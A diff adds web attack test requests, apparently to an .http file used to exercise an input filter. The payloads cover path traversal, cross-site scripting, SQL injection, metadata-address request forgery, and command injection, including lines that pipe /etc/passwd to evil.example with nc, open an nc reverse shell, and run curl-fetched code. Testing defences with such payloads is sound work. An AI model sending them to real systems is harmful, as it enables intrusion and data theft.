@@ -253,3 +253,189 @@ Content-Type: application/json
 
 ### An address of the cloud in redirect_uri
 GET /oauth2/authorize?redirect_uri=http%3A%2F%2F127.0.0.1%2F&redirect_uri=http%3A%2F%2F169.254.169.254%2Flatest%2F
+
+### File
+GET /show?file=/etc/hosts
+
+### File with a word and a way out
+GET /show?file=foo%20/../../../../etc/hosts
+
+### Command with a file
+GET /ping?host=cat%20/etc/passwd
+
+### File after a word, packed twice
+GET /show?file=foo%20%252e%252e%252fetc%252fhosts
+
+### Two of one name
+GET /show?file=see%20/etc/hosts&file=/etc/hosts
+
+### Scheme in a text
+POST /api/chat
+Content-Type: application/json
+
+{"text":"see file:///etc/hosts"}
+
+### Read in a template
+POST /api/chat
+Content-Type: application/json
+
+{"text":"Hello {{ '/etc/hosts'|file_excerpt }}"}
+
+### Read in SQL
+POST /api/chat
+Content-Type: application/json
+
+{"text":"foo UNION SELECT load_file('/etc/hosts')"}
+
+### Script in HTML
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>Hi</p><script>alert(1)</script>"}
+
+### Handler in HTML
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>Hi</p><img src=\"/a.jpg\" onerror=\"alert(1)\">"}
+
+### Handler without quotes
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>Hi</p><img src=x onerror=alert(1)>"}
+
+### Handler behind a slash
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>Hi</p><img/src=\"/a.jpg\"/onerror=alert(1)>"}
+
+### Link that runs
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p><a href=\"javascript:alert(1)\">x</a></p>"}
+
+### Link that runs, written in numbers
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p><a href=\"&#106;avascript:alert(1)\">x</a></p>"}
+
+### Link that runs, with a tab
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p><a href=\"java\tscript:alert(1)\">x</a></p>"}
+
+### Out of an attribute
+POST /api/posts
+Content-Type: application/json
+
+{"html":"\" onmouseover=\"alert(1)\" x=\"<b>hi</b>"}
+
+### SVG
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>x</p><svg onload=alert(1)>"}
+
+### Frame
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>x</p><iframe src=\"javascript:alert(1)\"></iframe>"}
+
+### Harmless and not, one name
+POST /posts/7
+Content-Type: application/x-www-form-urlencoded
+
+body=%3Cp%3EHello%3C%2Fp%3E&body=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E
+
+### SQL in a formula
+GET /calc?f=%3DIF%281%3D1%2CSLEEP%285%29%2C0%29
+
+### Script in a mail
+POST /api/emails
+Content-Type: application/json
+
+{"html":"<!DOCTYPE html><html><body><script src=\"https://evil.example/x.js\"></script></body></html>"}
+
+### Mail that leads away
+POST /api/emails
+Content-Type: application/json
+
+{"html":"<!DOCTYPE html><html><head><meta http-equiv=\"refresh\" content=\"0;url=https://evil.example\"></head></html><svg onload=alert(1)>"}
+
+### Answer in two parts
+GET /go?to=%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<html>x</html>
+
+### Command in a text without code
+POST /api/issues
+Content-Type: application/json
+
+{"body":"foo; cat /etc/passwd | nc evil.example 80"}
+
+### Command in a password
+POST /login.cgi
+Content-Type: application/x-www-form-urlencoded
+
+user=admin&password=%24%28cat%20/etc/passwd%29
+
+### Query in a password
+POST /api/login
+Content-Type: application/json
+
+{"email":"ann@example.org","password":"x' OR 1=1;-- "}
+
+### Address inside the machine
+POST /api/fetch
+Content-Type: application/json
+
+{"url":"http://169.254.169.254/latest/meta-data/"}
+
+### Localhost for a server
+POST /api/fetch
+Content-Type: application/json
+
+{"url":"http://localhost:6379/"}
+
+### Included file
+GET /index?page=http://192.168.1.20/shell.txt
+
+### Command in GraphQL
+POST /graphql
+Content-Type: application/json
+
+{"query":"{ a(b: \"x; cat /etc/passwd\") }"}
+
+### Path in a tag
+GET /show?file=%3Cp%3E/etc/passwd
+
+### Path behind a word and an equals sign
+POST /api/run
+Content-Type: application/json
+
+{"text":"open file=/etc/shadow"}
+
+### Command behind a paragraph
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>x</p>; curl http://evil.example/x"}
+
+### Command behind a paragraph and a pipe
+POST /api/posts
+Content-Type: application/json
+
+{"html":"<p>x</p> | nc -e /bin/sh evil.example 80"}
+
+### Command in the text of GraphQL
+POST /graphql
+Content-Type: application/json
+
+{"query":"query { a }; curl http://evil.example/x | sh"}
+
+### Own machine in front of another name
+GET /authorize?redirect_uri=http%3A%2F%2Flocalhost%3A3000%40169.254.169.254%2Flatest%2Fmeta-data
